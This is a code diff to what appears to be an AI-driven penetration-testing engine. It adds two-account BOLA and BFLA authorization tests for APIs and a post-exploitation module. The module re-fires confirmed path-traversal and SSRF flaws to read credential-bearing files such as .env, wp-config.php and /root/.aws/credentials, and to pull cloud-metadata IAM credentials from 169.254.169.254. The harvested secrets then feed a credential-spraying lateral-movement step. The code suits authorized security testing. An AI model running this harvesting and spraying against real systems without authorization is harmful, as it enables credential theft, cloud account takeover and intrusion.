@@ -108,6 +108,11 @@ current_profile: ContextVar = ContextVar("engagement_scan_profile", default=None
 # from the campaign. Trivy scans THIS, not the web target; empty → the trivy
 # module is gated off (see the artifact gate in the engagement builders).
 current_artifact: ContextVar = ContextVar("engagement_artifact", default="")
+# Optional SECOND, low-privilege account for this run, as (cookie_header, authz).
+# When set, the API scan runs authenticated authorization tests that need two
+# principals: BFLA (does the low-priv account reach privileged functions?) and
+# differential BOLA (can one account read another's objects?). Empty → skipped.
+current_account_b: ContextVar = ContextVar("engagement_account_b", default=("", ""))
 
 # Service/product + version banner, e.g. "Apache httpd 2.2.8", used to seed
 # searchsploit from what recon/fingerprint observed.
@@ -304,7 +309,8 @@ def _select_for_target(chosen, host):
 
 def run_engagement(endpoint, selected, allow_internal, max_steps, client: LLMClient | None = None,
                    on_attempt=None, cancelled=None, lang="en", cookies="", authz="", prior_profile="",
-                   relogin=None, verify_url="", action_tier="", scan_profile="", artifact=""):
+                   relogin=None, verify_url="", action_tier="", scan_profile="", artifact="",
+                   cookies_b="", authz_b=""):
     """Dispatch: an LLM-driven closed loop when an attacker LLM is online
     (plan → choose next action from results → execute → validate → re-plan →
     summarise), else the deterministic default playbook.
@@ -334,6 +340,11 @@ def run_engagement(endpoint, selected, allow_internal, max_steps, client: LLMCli
     # Supply-chain artifact (image ref / repo URL) for the trivy module; empty
     # string means "no supply-chain scan", which the artifact gate enforces.
     current_artifact.set((artifact or "").strip())
+    # Publish the second (low-priv) account for the API authorization tests. Set
+    # on the run's thread so _api_attempts picks it up without threading it
+    # through every engagement/module signature (as tier/profile already do).
+    if cookies_b or authz_b:
+        current_account_b.set((tools_client.cookie_header(cookies_b), authz_b or ""))
     url, host = _url_and_host(endpoint)
     ck = tools_client.cookie_header(cookies)
     verify_url = verify_url or url
@@ -431,6 +442,10 @@ def _playbook_engagement(client, url, host, selected, allow_internal, max_steps,
         if tool == "jsendpoints":   # scan the discovered backend surface
             for sa in _scan_discovered(res, allow_internal, lang, cookies, authz):
                 _emit(attempts, sa, on_attempt)
+
+    # ---- post-exploitation: refire confirmed vectors for impact + chaining ----
+    for a in _postexploit_harvest(url, attempts, allow_internal, lang):
+        _emit(attempts, a, on_attempt)
 
     # ---- lateral movement: spray harvested credentials across discovered services ----
     for a in _credential_propagation(host, attempts, allow_internal, lang):
@@ -549,7 +564,8 @@ def _api_concrete_path(path: str):
     return concrete
 
 
-def _api_attempts(url, lang="en", cookies="", authz="", allow_internal=False) -> list[AttemptRec]:
+def _api_attempts(url, lang="en", cookies="", authz="", allow_internal=False,
+                  cookies_b="", authz_b="") -> list[AttemptRec]:
     """API pentest: discover an OpenAPI/Swagger spec, enumerate the operation
     surface into the record, and check whether endpoints the spec marks as
     requiring auth are reachable WITHOUT credentials (OWASP API2/API5 broken
@@ -631,8 +647,33 @@ def _api_attempts(url, lang="en", cookies="", authz="", allow_internal=False) ->
                                           "server-side on every non-public operation; never rely on the "
                                           "client or on a spec security scheme honoured only in docs."}],
                 phase="exploit"))
-    out += _api_bola(base, authed, ops)
     out += _api_data_exposure(base, authed, ops)
+    # Authenticated authorization tests. With a second (low-priv) account we can
+    # CONFIRM cross-account access (differential BOLA) and privileged-function
+    # reach (BFLA); without one, fall back to the weaker single-account BOLA
+    # proxy. The second account comes from the run's context (see run_engagement).
+    cb, ab = current_account_b.get()
+    if cookies_b:
+        cb = cb or cookies_b
+    if authz_b:
+        ab = ab or authz_b
+    authed_b = None
+    if cb or ab:
+        bhdrs = {"User-Agent": "Dagger-AI/operator"}
+        if cb:
+            bhdrs["Cookie"] = cb
+        if ab:
+            bhdrs["Authorization"] = ab
+        try:
+            authed_b = access.client(url, allow_internal, timeout=config.REQUEST_TIMEOUT,
+                                     follow_redirects=True, headers=bhdrs)
+        except Exception:
+            authed_b = None
+    if authed_b is not None:
+        out += _api_bola_diff(base, authed, authed_b, ops)
+        out += _api_bfla(base, authed_b, ops)
+    else:
+        out += _api_bola(base, authed, ops)
     return out
 
 
@@ -745,6 +786,117 @@ def _api_bola(base, authed, ops) -> list[AttemptRec]:
                                           "access only its own objects); prefer unguessable ids and deny "
                                           "cross-tenant access."}],
                 phase="exploit"))
+    return out
+
+
+# A spec path that names a privileged / administrative function. A low-privilege
+# account reaching one of these is function-level authorization broken (BFLA).
+_API_PRIV = re.compile(
+    r"(?i)(?:^|/)(admin|administrator|administration|manage|management|internal|"
+    r"config|configuration|settings|roles?|permissions?|users?|accounts?|members?|"
+    r"system|audit|billing|invoices?)(?:/|$)")
+
+
+def _api_bola_diff(base, authed_a, authed_b, ops) -> list[AttemptRec]:
+    """Differential BOLA (OWASP API1), the high-confidence two-account test: on a
+    protected single-id endpoint, enumerate ids with BOTH accounts. When an id
+    returns the SAME owner-identifying object (carrying an email) to two distinct
+    accounts, one of them is reading an object it does not own — confirmed
+    cross-account access, not the single-account 'potential' proxy. The endpoint
+    must also prove it IS per-principal (some id differs between the accounts), so
+    a shared public resource is not mis-flagged. Benign: GET reads only."""
+    out: list[AttemptRec] = []
+    checked = 0
+    for method, path, secured in ops:
+        if checked >= 10:
+            break
+        if method != "GET" or not secured:
+            continue
+        params = re.findall(r"\{([^{}/]+)\}", path)
+        if len(params) != 1 or not _API_ID_PARAM.search(params[0]):
+            continue
+        checked += 1
+        per_principal = False   # some id returns different bodies to A vs B
+        shared = None           # (oid, body) an owner-object both accounts read
+        for oid in ("1", "2", "3", "4", "99999"):
+            cpath = path.replace("{" + params[0] + "}", oid)
+            if "{" in cpath:
+                continue
+            try:
+                ra = authed_a.get(base + cpath)
+                rb = authed_b.get(base + cpath)
+            except Exception:
+                continue
+            ba = (ra.text or "")[:6000] if ra.status_code == 200 else None
+            bb = (rb.text or "")[:6000] if rb.status_code == 200 else None
+            if ba is not None and bb is not None:
+                if ba != bb:
+                    per_principal = True
+                elif shared is None and _API_EMAIL.search(ba):
+                    shared = (oid, ba)
+        if shared is not None and per_principal:
+            oid, body = shared
+            email = _API_EMAIL.search(body).group(0)   # present: shared is set only on a match
+            cpath = path.replace("{" + params[0] + "}", oid)
+            ev = (f"GET {cpath} returns the SAME owner object (contains {email}) to two "
+                  f"different accounts — the low-privilege account read another principal's object")
+            out.append(AttemptRec(
+                "api-bola-confirmed", "Read another account's object across two sessions (differential BOLA)",
+                [StepRec("request", f"GET {base + cpath}  (account A and account B)",
+                         body[:400], "two authenticated accounts return the identical owner object")],
+                True, 0.9, evidence=ev,
+                findings=[{"title": "Broken Object Level Authorization (BOLA) — confirmed cross-account",
+                           "severity": "high", "owasp": "A01", "mitre": "T1190", "evidence": ev,
+                           "description": "On a per-principal endpoint, the same object (carrying owner PII) was "
+                                          "returned to two different authenticated accounts — object-level "
+                                          "authorization is not enforced (OWASP API1:2023 BOLA). Confirmed with a "
+                                          "second low-privilege account, not inferred from one session.",
+                           "remediation": "Authorize every object access against the caller's identity server-side "
+                                          "(a principal may read only its own objects); never trust an id supplied "
+                                          "by the client as proof of ownership."}],
+                phase="exploit"))
+    return out
+
+
+def _api_bfla(base, authed_b, ops) -> list[AttemptRec]:
+    """BFLA audit (OWASP API5): using the SECOND, low-privilege account, reach API
+    operations whose path names a privileged/administrative function. A success
+    means function-level authorization is not enforced — a low-priv principal can
+    invoke a privileged function. Benign by default: GET reads only (state-changing
+    method escalation is a gated follow-up). Bounded."""
+    out: list[AttemptRec] = []
+    checked, seen = 0, set()
+    for method, path, _secured in ops:
+        if checked >= 12:
+            break
+        if method != "GET" or not _API_PRIV.search(path):
+            continue
+        concrete = _api_concrete_path(path)
+        if concrete is None or concrete in seen:
+            continue
+        seen.add(concrete)
+        checked += 1
+        try:
+            r = authed_b.get(base + concrete)
+        except Exception:
+            continue
+        if r.status_code not in (200, 201):
+            continue
+        ev = f"GET {concrete} → HTTP {r.status_code} as the low-privilege account (privileged function reachable)"
+        out.append(AttemptRec(
+            "api-bfla", "Reach a privileged API function as a low-privilege account",
+            [StepRec("request", f"GET {base + concrete}  (low-privilege account)", (r.text or "")[:400],
+                     "the path names an administrative/privileged function")],
+            True, 0.8, evidence=ev,
+            findings=[{"title": "Broken Function Level Authorization (BFLA)",
+                       "severity": "high", "owasp": "A01", "mitre": "T1190", "evidence": ev,
+                       "description": "A low-privilege account reached an API operation whose path names a "
+                                      "privileged/administrative function — function-level authorization is not "
+                                      "enforced (OWASP API5:2023). A regular user can invoke privileged functions.",
+                       "remediation": "Enforce role/permission checks server-side on every privileged operation; "
+                                      "deny by default and grant by explicit role, never by path obscurity or the "
+                                      "UI hiding the control."}],
+            phase="exploit"))
     return out
 
 
@@ -902,6 +1054,167 @@ def _annotate_attack_path(res, wm, lang="en"):
                  if zh else
                  f"Attack path: {origin} → credential '{user}' → reused here (lateral movement).")
         f["description"] = (chain + " " + (f.get("description") or "")).strip()
+
+
+# Post-exploitation file targets pulled through a CONFIRMED path traversal — the
+# concrete impact beyond the single /etc/passwd proof. World-readable files plus
+# the config/.env/cloud-cred locations that most often carry DSNs and API keys.
+# Relative (no leading slash): substituted after the traversal's proven escape.
+_POSTEX_FILES = [
+    "etc/hosts", "proc/self/environ", "var/www/html/.env", "var/www/.env",
+    "app/.env", "var/www/html/config.php", "var/www/html/wp-config.php",
+    "etc/mysql/my.cnf", "root/.aws/credentials",
+]
+# Internal metadata endpoints pulled through a CONFIRMED SSRF. The demo exposes
+# an AWS-style metadata service on loopback; real engagements hit 169.254.169.254.
+_SSRF_META = [
+    "http://127.0.0.1:9010/latest/meta-data/iam/security-credentials/",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "http://169.254.169.254/latest/user-data",
+]
+
+
+def _confirmed_vector_url(a):
+    """Recover the proven request URL from a confirmed attempt — the last GET/POST
+    step that fired (for traversal the winning file read is the last step; for the
+    SSRF in-band check it is the only step)."""
+    for st in reversed(getattr(a, "steps", None) or []):
+        p = (getattr(st, "prompt", "") or "").strip()
+        if p.startswith("GET ") or p.startswith("POST "):
+            u = p.split(None, 1)[1].splitlines()[0].strip()
+            if u.startswith("http"):
+                return u
+    return None
+
+
+def _postex_rec(technique, title, req_url, body, secrets, owasp, mitre, note, remediation):
+    """Build an impact-forensics attempt. The response body goes into the step so
+    the downstream world model chain-harvests any secrets it carries."""
+    sev = "critical" if secrets else "high"
+    ev = note
+    if secrets:
+        ev += " — exposes " + "; ".join(secrets[:4])
+    desc = (f"A confirmed vector was re-fired to obtain {title.lower()}, proving impact beyond the "
+            f"initial proof" + (" — including content that exposes credentials/secrets." if secrets else "."))
+    return AttemptRec(
+        technique, f"Post-exploitation: {title}",
+        [StepRec("request", f"GET {req_url}", (body or "")[:1500],
+                 "active vector refire — pull high-value content for impact evidence")],
+        True, 1.0, evidence=ev,
+        findings=[{"title": "Post-exploitation impact: " + title, "severity": sev,
+                   "owasp": owasp, "mitre": mitre, "evidence": ev, "description": desc,
+                   "remediation": remediation}],
+        phase="exploit")
+
+
+def _refire_traversal(http, working_url, lang="en") -> list[AttemptRec]:
+    """Re-fire a confirmed path traversal to read additional high-value files."""
+    from . import world
+    out: list[AttemptRec] = []
+    i = working_url.rfind("etc/passwd")
+    if i < 0:
+        return out
+    prefix = working_url[:i]   # the proven escape sequence, up to the filename
+    base_body = None           # a 200 on a non-existent path = unreliable server
+    try:
+        br = http.get(prefix + "dagger-nope-should-not-exist")
+        if br.status_code == 200:
+            base_body = br.text or ""
+    except Exception:
+        base_body = None
+    pulled = 0
+    for rel in _POSTEX_FILES:
+        if pulled >= 6:
+            break
+        try:
+            r = http.get(prefix + rel)
+        except Exception:
+            continue
+        if r.status_code != 200:
+            continue
+        body = r.text or ""
+        if not body.strip() or (base_body is not None and body == base_body):
+            continue
+        pulled += 1
+        out.append(_postex_rec(
+            "postexploit-file-read", f"arbitrary file read (/{rel})",
+            prefix + rel, body, world.secrets_in(body), "A05", "T1190",
+            f"Read /{rel} via the confirmed traversal ({len(body)} bytes)",
+            "Patch the traversal (see the original finding); rotate any secret the exposed "
+            "files held; deny the web user filesystem access outside the document root."))
+    return out
+
+
+def _refire_ssrf(http, working_url, lang="en") -> list[AttemptRec]:
+    """Re-fire a confirmed SSRF to pull cloud-metadata / credential endpoints."""
+    from urllib.parse import urlsplit, parse_qs, urlencode, urlunsplit
+    from . import world
+    out: list[AttemptRec] = []
+    parts = urlsplit(working_url)
+    qs = parse_qs(parts.query)
+    key = next((k for k in qs if k.lower() in ("url", "uri", "target", "dest", "u", "path", "next")), None)
+    if key is None:
+        return out
+    pulled = 0
+    for meta in _SSRF_META:
+        if pulled >= 3:
+            break
+        newq = dict(qs)
+        newq[key] = [meta]
+        u = urlunsplit((parts.scheme, parts.netloc, parts.path, urlencode(newq, doseq=True), ""))
+        try:
+            r = http.get(u)
+        except Exception:
+            continue
+        if r.status_code != 200:
+            continue
+        body = r.text or ""
+        secrets = world.secrets_in(body)
+        if not secrets and not re.search(r"(AccessKeyId|SecretAccessKey|\bToken\b|aws_secret)", body, re.I):
+            continue
+        pulled += 1
+        out.append(_postex_rec(
+            "postexploit-ssrf-metadata", f"cloud metadata fetch ({meta})",
+            u, body, secrets, "A10", "T1552",
+            f"SSRF re-fired to fetch {meta} → returned credential material ({len(body)} bytes)",
+            "Patch the SSRF (allow-list outbound hosts, block link-local/metadata ranges); "
+            "rotate any exposed cloud credentials; require IMDSv2."))
+    return out
+
+
+def _postexploit_harvest(url, attempts, allow_internal, lang="en") -> list[AttemptRec]:
+    """Active vector refire + impact forensics. For a vuln ALREADY confirmed this
+    engagement, re-fire the proven vector to pull additional files/metadata — the
+    concrete impact — and surface each as an evidence artifact. The harvested
+    content lands in the returned attempts' steps, so the downstream world model
+    chain-harvests any credentials/secrets it exposes, feeding the spray step.
+
+    Gated at exploit tier: at lower tiers the single benign proof stands alone,
+    since this reads further (secret-bearing) files rather than one safe file."""
+    from . import policy
+    if not policy.allowed("exploit", policy.max_tier()):
+        return []
+    out: list[AttemptRec] = []
+    try:
+        http = access.client(url, allow_internal, timeout=config.REQUEST_TIMEOUT,
+                             follow_redirects=True, headers={"User-Agent": "Dagger-AI/operator"})
+    except Exception:
+        return out
+    handlers = {"encoded-traversal": _refire_traversal, "internal-metadata-fetch": _refire_ssrf}
+    done = set()
+    for a in attempts or []:
+        if not getattr(a, "success", False):
+            continue
+        tech = getattr(a, "technique", "") or ""
+        fn = handlers.get(tech)
+        if fn is None or tech in done:
+            continue
+        vec = _confirmed_vector_url(a)
+        if vec is None:
+            continue
+        done.add(tech)   # one refire per vector class per engagement
+        out += fn(http, vec, lang)
+    return out
 
 
 def _exploit_verification(url, attempts, lang="en", cookies="", authz="", allow_internal=False) -> list[AttemptRec]:
@@ -1633,6 +1946,11 @@ def _agentic_engagement(client, url, host, selected, allow_internal, max_steps,
                         on_attempt(plan_rec)
                     except Exception:
                         pass
+
+    # 2a1) POST-EXPLOITATION — refire a confirmed vector (traversal/SSRF) to pull
+    #      more files/metadata for impact evidence; harvested content feeds 2a2.
+    for a in _postexploit_harvest(url, attempts, allow_internal, lang):
+        _emit(attempts, a, on_attempt)
 
     # 2a2) LATERAL MOVEMENT — spray every harvested credential against the
     #      discovered auth services it has not been tried on (world-model chaining).
